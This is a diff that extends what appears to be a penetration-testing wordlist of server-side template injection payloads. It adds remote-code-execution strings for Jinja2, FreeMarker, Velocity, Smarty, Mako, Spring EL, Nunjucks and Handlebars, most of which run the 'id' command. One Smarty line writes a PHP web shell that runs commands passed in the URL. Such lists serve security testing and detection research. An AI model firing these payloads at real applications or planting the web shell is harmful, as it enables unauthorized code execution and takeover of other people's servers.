@@ -295,3 +295,38 @@ ${"bash,-c,id".split(",").execute().in.text}
 ${class.getName()}
 #set($a='')${a.class}
 <%= undefined %>
+
+# ── JINJA2 / FLASK RCE (more variants) ──
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{lipsum.__globals__.os.popen('id').read()}}
+{{''.__class__.__mro__[1].__subclasses__()[396]('id',shell=True,stdout=-1).communicate()}}
+{%for c in [].__class__.__base__.__subclasses__()%}{%if c.__name__=='catch_warnings'%}{{c.__init__.__globals__['__builtins__'].eval("__import__('os').popen('id').read()")}}{%endif%}{%endfor%}
+
+# ── TWIG (PHP) RCE ──
+
+# ── FREEMARKER (Java) RCE ──
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+${"freemarker.template.utility.Execute"?new()("id")}
+<#assign value="freemarker.template.utility.ObjectConstructor"?new()>
+
+# ── VELOCITY (Java) RCE ──
+#set($e="e")$e.getClass().forName("java.lang.Runtime").getMethod("getRuntime",null).invoke(null,null).exec("id")
+#set($x=$class.inspect("java.lang.Runtime").type.getRuntime().exec("id"))
+
+# ── SMARTY (PHP) RCE ──
+{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,"<?php passthru($_GET['c']); ?>",self::clearConfig())}
+
+# ── MAKO (Python) RCE ──
+${self.module.cache.util.os.system('id')}
+
+# ── PEBBLE / SPRING EL RCE ──
+{% set cmd = 'id' %}{{ (1).TYPE.forName('java.lang.Runtime').methods[6].invoke(null).exec(cmd) }}
+#{T(java.lang.Runtime).getRuntime().exec('id')}
+
+# ── NUNJUCKS / EJS (Node) RCE ──
+{{range.constructor("return global.process.mainModule.require('child_process').execSync('id')")()}}
+{{''.constructor.constructor("return process.mainModule.require('child_process').execSync('id')")()}}
+
+# ── GROOVY / THYMELEAF / HANDLEBARS ──
+${T(java.lang.Runtime).getRuntime().exec('id').text}
+{{#with "s" as |string|}}{{#with split}}{{this.pop}}{{this.push (lookup string.sub "constructor")}}{{/with}}{{/with}}
